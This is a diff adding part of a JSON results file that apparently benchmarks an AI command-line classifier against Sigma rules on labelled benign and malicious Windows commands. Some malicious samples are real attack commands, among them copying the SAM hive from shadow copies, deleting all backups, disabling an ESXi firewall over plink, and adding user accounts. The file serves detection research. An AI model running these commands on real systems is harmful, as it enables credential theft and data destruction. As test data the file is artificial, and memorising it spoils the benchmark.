+    "reasons": [],
+    "detail": "technique not in the allowed list",
+    "seconds": 19.39,
+    "model_input": "powershell.exe -Command \"$C:\\ProgramData\\Tools\\x64\\CreateThreadNative.exe -debug\""
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "dev-m028",
+   "label": "malicious",
+   "rules_flag": true,
+   "rules": [
+    {
+     "title": "All Backups Deleted Via Wbadmin.EXE",
+     "author": "frack113, Nasreddine Bencherchali (Nextron Systems)",
+     "id": "639c9081-f482-47d3-a0bd-ddee3d4ecd76"
+    }
+   ],
+   "ai": {
+    "prompt_version": "cmdline-1.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 9.547,
+    "model_input": "wbadmin delete systemstatebackup -keepVersions:0"
+   },
+   "ai_flag": false,
+   "combined_flag": true
+  },
+  {
+   "id": "dev-b022",
+   "label": "benign",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-1.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 12.5,
+    "model_input": "sc query state= all"
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "dev-b023",
+   "label": "benign",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-1.0",
+    "status": "answered",
+    "verdict": "suspicious",
+    "techniques": [
+     "T1059.001"
+    ],
+    "reasons": [
+     "Install-Module PSWindowsUpdate -Scope CurrentUser -Force"
+    ],
+    "detail": null,
+    "seconds": 16.188,
+    "model_input": "powershell.exe -Command \"Install-Module PSWindowsUpdate -Scope CurrentUser -Force\""
+   },
+   "ai_flag": true,
+   "combined_flag": true
+  },
+  {
+   "id": "dev-b003",
+   "label": "benign",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-1.0",
+    "status": "answered",
+    "verdict": "suspicious",
+    "techniques": [
+     "T1059.001"
+    ],
+    "reasons": [
+     "https://[HOST_1]/dist/v22.12.0/node-v22.12.0-x64.msi"
+    ],
+    "detail": null,
+    "seconds": 24.0,
+    "model_input": "curl.exe -o D:\\Downloads\\node-v22-x64.msi https://[HOST_1]/dist/v22.12.0/node-v22.12.0-x64.msi"
+   },
+   "ai_flag": true,
+   "combined_flag": true
+  },
+  {
+   "id": "dev-m015",
+   "label": "malicious",
+   "rules_flag": true,
+   "rules": [
+    {
+     "title": "RemoteFXvGPUDisablement Abuse Via AtomicTestHarnesses",
+     "author": "frack113",
+     "id": "a6fc3c46-23b8-4996-9ea2-573f4c4d88c5"
+    }
+   ],
+   "ai": {
+    "prompt_version": "cmdline-1.0",
+    "status": "answered",
+    "verdict": "suspicious",
+    "techniques": [
+     "T1059.001"
+    ],
+    "reasons": [
+     "Invoke-ATHRemoteFXvGPUDisablementCommand",
+     "-ModuleName foo",
+     "-ModulePath $PWD"
+    ],
+    "detail": null,
+    "seconds": 19.968,
+    "model_input": "powershell.exe -Command \"Invoke-ATHRemoteFXvGPUDisablementCommand -ModuleName foo -ModulePath $PWD\""
+   },
+   "ai_flag": true,
+   "combined_flag": true
+  },
+  {
+   "id": "dev-b009",
+   "label": "benign",
+   "rules_flag": true,
+   "rules": [
+    {
+     "title": "Suspicious Execution of Shutdown",
+     "author": "frack113",
+     "id": "34ebb878-1b15-4895-b352-ca2eeb99b274"
+    }
+   ],
+   "ai": {
+    "prompt_version": "cmdline-1.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 8.453,
+    "model_input": "shutdown /r /t 300 /c \"Scheduled maintenance restart\""
+   },
+   "ai_flag": false,
+   "combined_flag": true
+  },
+  {
+   "id": "dev-b005",
+   "label": "benign",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-1.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 10.047,
+    "model_input": "reg query \"HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Uninstall\" /s /f DisplayName"
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "dev-b037",
+   "label": "benign",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-1.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 12.656,
+    "model_input": "cmd.exe /c copy \\\\[HOST_1]\\deploy\\agent_setup.msi C:\\Installers\\"
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "dev-m021",
+   "label": "malicious",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-1.0",
+    "status": "answered",
+    "verdict": "suspicious",
+    "techniques": [
+     "T1098",
+     "T1003"
+    ],
+    "reasons": [
+     "-ssh update.local",
+     "-l root",
+     "-pw n/a"
+    ],
+    "detail": null,
+    "seconds": 20.453,
+    "model_input": "C:\\ProgramData\\Tools\\plink.exe -ssh update.local -l root -pw n/a -m C:\\ProgramData\\Tools\\..\\updates\\pkg\\src\\esxi_disable_firewall.txt"
+   },
+   "ai_flag": true,
+   "combined_flag": true
+  },
+  {
+   "id": "dev-b028",
+   "label": "benign",
+   "rules_flag": true,
+   "rules": [
+    {
+     "title": "Suspicious Driver Install by pnputil.exe",
+     "author": "Hai Vaknin @LuxNoBulIshit, Avihay eldad  @aloneliassaf, Austin Songer @austinsonger",
+     "id": "a2ea3ae7-d3d0-40a0-a55c-25a45c87cac1"
+    }
+   ],
+   "ai": {
+    "prompt_version": "cmdline-1.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 9.735,
+    "model_input": "pnputil /add-driver D:\\Drivers\\extracted\\*.inf /install"
+   },
+   "ai_flag": false,
+   "combined_flag": true
+  },
+  {
+   "id": "dev-b025",
+   "label": "benign",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-1.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 10.859,
+    "model_input": "compact /c /s:D:\\Archive"
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "dev-b006",
+   "label": "benign",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-1.0",
+    "status": "answered",
+    "verdict": "suspicious",
+    "techniques": [
+     "T1059.001"
+    ],
+    "reasons": [
+     "diskpart /s C:\\Scripts\\list_disks.txt"
+    ],
+    "detail": null,
+    "seconds": 17.953,
+    "model_input": "diskpart /s C:\\Scripts\\list_disks.txt"
+   },
+   "ai_flag": true,
+   "combined_flag": true
+  },
+  {
+   "id": "dev-m039",
+   "label": "malicious",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-1.0",
+    "status": "refused",
+    "verdict": null,
+    "techniques": [],
+    "reasons": [],
+    "detail": "reason not found in the command line",
+    "seconds": 19.344,
+    "model_input": "powershell.exe -Command \"Start-Process -FilePath \\\"C:\\Program Files (x86)\\AutoIt3\\AutoIt3.exe\\\" -ArgumentList \\\"C:\\ProgramData\\Tools\\calc.au3\\\"\""
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "dev-b040",
+   "label": "benign",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-1.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 10.907,
+    "model_input": "mklink /D C:\\Tools\\current C:\\Tools\\v2.4"
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "dev-b035",
+   "label": "benign",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-1.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 9.5,
+    "model_input": "quser"
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "dev-b030",
+   "label": "benign",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-1.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 9.328,
+    "model_input": "msinfo32 /report C:\\Reports\\sysinfo.txt"
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "dev-m002",
+   "label": "malicious",
+   "rules_flag": true,
+   "rules": [
+    {
+     "title": "Set Suspicious Files as System Files Using Attrib.EXE",
+     "author": "Nasreddine Bencherchali (Nextron Systems)",
+     "id": "efec536f-72e8-4656-8960-5e85d091345b"
+    }
+   ],
+   "ai": {
+    "prompt_version": "cmdline-1.0",
+    "status": "answered",
+    "verdict": "suspicious",
+    "techniques": [
+     "T1070.004"
+    ],
+    "reasons": [
+     "+s %temp%\\"
+    ],
+    "detail": null,
+    "seconds": 13.468,
+    "model_input": "attrib.exe +s %temp%\\pkg.txt"
+   },
+   "ai_flag": true,
+   "combined_flag": true
+  },
+  {
+   "id": "dev-b011",
+   "label": "benign",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-1.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 8.578,
+    "model_input": "w32tm /query /status"
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "dev-m027",
+   "label": "malicious",
+   "rules_flag": true,
+   "rules": [
+    {
+     "title": "Execution Of Non-Existing File",
+     "author": "Max Altgelt (Nextron Systems)",
+     "id": "71158e3f-df67-472b-930e-7d287acaa3e1"
+    }
+   ],
+   "ai": {
+    "prompt_version": "cmdline-1.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 8.375,
+    "model_input": "\"%PROGRAMFILES(x86)%/Radmin Viewer 3/Radmin.exe\""
+   },
+   "ai_flag": false,
+   "combined_flag": true
+  },
+  {
+   "id": "dev-b033",
+   "label": "benign",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-1.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 8.125,
+    "model_input": "sc config Spooler start= auto"
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "dev-b013",
+   "label": "benign",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-1.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 8.984,
+    "model_input": "powershell.exe -Command \"Compress-Archive -Path D:\\Projects\\Q4 -DestinationPath D:\\Archive\\Q4.zip\""
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "dev-m038",
+   "label": "malicious",
+   "rules_flag": true,
+   "rules": [
+    {
+     "title": "Copying Sensitive Files with Credential Data",
+     "author": "Teymur Kheirkhabarov, Daniil Yugoslavskiy, oscd.community",
+     "id": "e7be6119-fc37-43f0-ad4f-1f3f99be2f9f"
+    },
+    {
+     "title": "Sensitive File Access Via Volume Shadow Copy Backup",
+     "author": "Max Altgelt (Nextron Systems), Tobias Michalski (Nextron Systems)",
+     "id": "f57f8d16-1f39-4dcb-a604-6c73d9b54b3d"
+    }
+   ],
+   "ai": {
+    "prompt_version": "cmdline-1.0",
+    "status": "refused",
+    "verdict": null,
+    "techniques": [],
+    "reasons": [],
+    "detail": "reason not found in the command line",
+    "seconds": 35.656,
+    "model_input": "cmd.exe /c for /L %a in (1,1,10) do @(certutil -f -v -encodehex \"\\\\?\\GLOBALROOT\\Device\\HarddiskVolumeShadowCopy%a\\Windows\\System32\\config\\SAM\" %temp%\\SAMvss%a 2 >nul 2>&1) & dir /B %temp%\\SAMvss*"
+   },
+   "ai_flag": false,
+   "combined_flag": true
+  },
+  {
+   "id": "dev-m003",
+   "label": "malicious",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-1.0",
+    "status": "refused",
+    "verdict": null,
+    "techniques": [],
+    "reasons": [],
+    "detail": "technique not in the allowed list",
+    "seconds": 18.406,
+    "model_input": "powershell.exe -Command \"Send-MailMessage -From [USER_1] -To [USER_1] -Subject \\\"pkg Update Test\\\" -Attachments C:\\Windows\\System32\\notepad.exe -SmtpServer [IP_1]\""
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "dev-b016",
+   "label": "benign",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-1.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 8.218,
+    "model_input": "perfmon /report"
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "dev-m006",
+   "label": "malicious",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-1.0",
+    "status": "refused",
+    "verdict": null,
+    "techniques": [],
+    "reasons": [],
+    "detail": "reason not found in the command line",
+    "seconds": 27.031,
+    "model_input": "rundll32.exe ieadvpack.dll,LaunchINFSection \"C:\\ProgramData\\Tools\\pkg.inf\",DefaultInstall_SingleUser,1,"
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "dev-b038",
+   "label": "benign",
+   "rules_flag": true,
+   "rules": [
+    {
+     "title": "Potentially Suspicious EventLog Recon Activity Using Log Query Utilities",
+     "author": "Nasreddine Bencherchali (Nextron Systems), X__Junior (Nextron Systems)",
+     "id": "beaa66d6-aa1b-4e3c-80f5-e0145369bfaf"
+    }
+   ],
+   "ai": {
+    "prompt_version": "cmdline-1.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 11.954,
+    "model_input": "powershell.exe -Command \"Get-WinEvent -LogName Security -MaxEvents 50 | Format-List\""
+   },
+   "ai_flag": false,
+   "combined_flag": true
+  },
+  {
+   "id": "dev-b027",
+   "label": "benign",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-1.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 10.234,
+    "model_input": "dsquery user -name \"Smith*\""
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "dev-m019",
+   "label": "malicious",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-1.0",
+    "status": "refused",
+    "verdict": null,
+    "techniques": [],
+    "reasons": [],
+    "detail": "reason not found in the command line",
+    "seconds": 32.032,
+    "model_input": "powershell.exe -Command \"$C:\\ProgramData\\Tools\\x64\\CreateProcess.exe -program \\\"C:\\Windows\\System32\\werfault.exe\\\" -debug\""
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "dev-m037",
+   "label": "malicious",
+   "rules_flag": true,
+   "rules": [
+    {
+     "title": "New User Created Via Net.EXE",
+     "author": "Endgame, JHasenbusch (adapted to Sigma for oscd.community)",
+     "id": "cd219ff3-fa99-45d4-8380-a7d15116c6dc"
+    }
+   ],
+   "ai": {
+    "prompt_version": "cmdline-1.0",
+    "status": "answered",
+    "verdict": "suspicious",
+    "techniques": [
+     "T1003.004"
+    ],
+    "reasons": [
+     "net user [USER_1] [SECRET_1] /add /active:yes"
+    ],
+    "detail": null,
+    "seconds": 17.859,
+    "model_input": "net user [USER_1] [SECRET_1] /add /active:yes"
+   },
+   "ai_flag": true,
+   "combined_flag": true
+  },
+  {
+   "id": "dev-b017",
+   "label": "benign",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-1.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 10.125,
+    "model_input": "gpresult /h C:\\Reports\\gp_report.html"
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "dev-b012",
+   "label": "benign",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-1.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 10.296,
+    "model_input": "manage-bde -status C:"
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  }
+ ]
+}
